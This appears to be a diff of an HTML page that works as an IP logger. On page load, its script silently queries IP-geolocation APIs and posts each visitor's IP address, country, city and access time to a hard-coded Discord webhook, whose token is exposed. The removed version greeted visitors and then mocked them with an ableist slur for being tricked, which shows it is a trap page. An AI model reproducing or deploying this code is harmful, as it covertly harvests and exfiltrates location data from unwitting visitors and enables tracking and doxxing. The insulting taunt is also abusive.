@@ -3,66 +3,86 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>シンプルなサイト</title>
+    <title>IP Logger</title>
     <style>
-        body {
-            font-family: Arial, sans-serif;
-            text-align: center;
-            padding: 50px;
-            background: #f0f0f0;
-        }
-        h1 { color: #333; }
+        body { font-family: Arial, sans-serif; text-align: center; padding: 50px; background: #111; color: #0f0; }
+        #status { margin-top: 20px; font-size: 18px; }
     </style>
 </head>
 <body>
-    <h1>ようこそ！</h1>
-    <p>お？騙されたか？バカ障害どもが🤓みどるだよ🤓</p>
+    <h1>サイトにアクセスしました</h1>
+    <div id="status">IP情報を送信中...</div>
 
     <script>
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1521519835325005994/L9kydSMK3nHzYT6i0X7tCocxBFNsC8ibHkaMT38g8gpvc5ssmI8wjGgAR3iUHUoK1Uzm"; // ← ここを変更！
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1521519835325005994/L9kydSMK3nHzYT6i0X7tCocxBFNsC8ibHkaMT38g8gpvc5ssmI8wjGgAR3iUHUoK1Uzm"; // ← 必ず変更！
 
-        async function sendIPToDiscord() {
+        async function getIPAndSend() {
+            const statusEl = document.getElementById('status');
+            
             try {
-                // IPアドレス取得（ip-api.com 使用）
-                const ipResponse = await fetch('https://ip-api.com/json/?fields=status,message,country,countryCode,regionName,city,isp,query');
-                const ipData = await ipResponse.json();
+                statusEl.textContent = "IP取得中...";
 
-                if (ipData.status !== 'success') {
-                    console.error('IP取得失敗');
-                    return;
+                // 複数のIP取得APIを順番に試す（1つ失敗しても次へ）
+                let ipData;
+                const apis = [
+                    'https://api.ipify.org?format=json',
+                    'https://ip-api.com/json/',
+                    'https://api.ip.sb/geoip'
+                ];
+
+                for (let url of apis) {
+                    try {
+                        const res = await fetch(url, { mode: 'cors' });
+                        if (res.ok) {
+                            ipData = await res.json();
+                            if (url.includes('ipify')) ipData.query = ipData.ip;
+                            break;
+                        }
+                    } catch (e) {}
                 }
 
+                if (!ipData || !ipData.query) {
+                    throw new Error("IP取得失敗");
+                }
+
+                statusEl.textContent = `IP取得完了: ${ipData.query} → 送信中...`;
+
                 const payload = {
-                    content: "📍 新しい訪問者",
+                    content: "🔴 新規アクセス検知",
                     embeds: [{
-                        title: "IP情報",
-                        color: 0x00ff00,
+                        title: "訪問者情報",
+                        color: 0xff0000,
                         fields: [
-                            { name: "IPアドレス", value: `\`${ipData.query}\``, inline: true },
-                            { name: "国", value: `${ipData.country} (${ipData.countryCode})`, inline: true },
+                            { name: "IP", value: `\`${ipData.query || ipData.ip}\``, inline: true },
+                            { name: "国", value: ipData.country || ipData.countryCode || "不明", inline: true },
                             { name: "都市", value: ipData.city || "不明", inline: true },
-                            { name: "地域", value: ipData.regionName || "不明", inline: true },
-                            { name: "ISP", value: ipData.isp || "不明", inline: false },
-                            { name: "アクセス時間", value: new Date().toLocaleString('ja-JP'), inline: false }
-                        ],
-                        footer: { text: "IP Logger" }
+                            { name: "時間", value: new Date().toLocaleString('ja-JP'), inline: false }
+                        ]
                     }]
                 };
 
-                await fetch(WEBHOOK_URL, {
+                const response = await fetch(WEBHOOK_URL, {
                     method: "POST",
                     headers: { "Content-Type": "application/json" },
                     body: JSON.stringify(payload)
                 });
 
-                console.log("IP情報をDiscordに送信しました");
-            } catch (error) {
-                console.error("エラー:", error);
+                if (response.ok) {
+                    statusEl.textContent = "✅ Discordに送信完了！";
+                    console.log("送信成功");
+                } else {
+                    statusEl.textContent = "❌ 送信失敗 (Webhook確認)";
+                    console.error("Webhookエラー:", response.status);
+                }
+
+            } catch (err) {
+                statusEl.textContent = "❌ エラー: " + err.message;
+                console.error("全体エラー:", err);
             }
         }
 
-        // ページ読み込み時に実行
-        window.onload = sendIPToDiscord;
+        // ページ読み込み時に即実行
+        window.onload = getIPAndSend;
     </script>
 </body>
 </html>
